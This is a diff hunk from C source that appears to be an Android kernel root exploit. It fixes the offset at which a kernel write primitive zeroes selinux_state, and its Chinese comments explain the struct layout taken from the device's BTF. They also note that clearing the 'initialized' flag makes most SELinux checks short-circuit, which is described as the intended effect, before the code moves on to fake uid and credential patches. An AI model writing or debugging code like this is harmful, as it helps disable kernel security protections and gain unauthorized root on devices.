@@ -2282,7 +2282,27 @@ int main(int argc, char **argv)
          *   selinux → fake_uid → fake_cred
          * 与 RootMaster 的相对次序一致（selinux 最先、uid 修补次之）。
          */
-        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
+        /*
+         * enforcing 在 selinux_state + 0x0，不是 -7。
+         *
+         * 从你这台机器的 boot.img BTF 读出的真实布局：
+         *   SELSTATE enforcing   @ 0x0   (bool, 1 字节)
+         *   SELSTATE initialized @ 0x1
+         *   SELSTATE policycap   @ 0x2
+         *   SELSTATE status_page @ 0x10
+         *   SELSTATE policy      @ 0x48
+         *   SELSTATE size = 0x80
+         *
+         * 上游 struct selinux_state 是 __randomize_layout，字段顺序按构建
+         * 随机化；-7 是给别的布局（enforcing 在结构尾部）准备的偏移。
+         * 在我们的内核上写 -7 等于往 selinux_state **前面** 7 字节写 0，
+         * 那是相邻的其它内核变量 —— 每次都崩在这里。
+         *
+         * 写原语只能整 8 字节写，所以 enforcing/initialized/policycap
+         * 会被一起清掉。initialized 变 0 会让 selinux_initialized() 返回
+         * false，进而让多数 SELinux 检查短路 —— 这正是我们想要的效果。
+         */
+        if (stage_write(SELINUX_STATE_STATIC + g_slide, 0,
                         "selinux", raw, NULL))
             park_forever("selinux write failed");
         /*
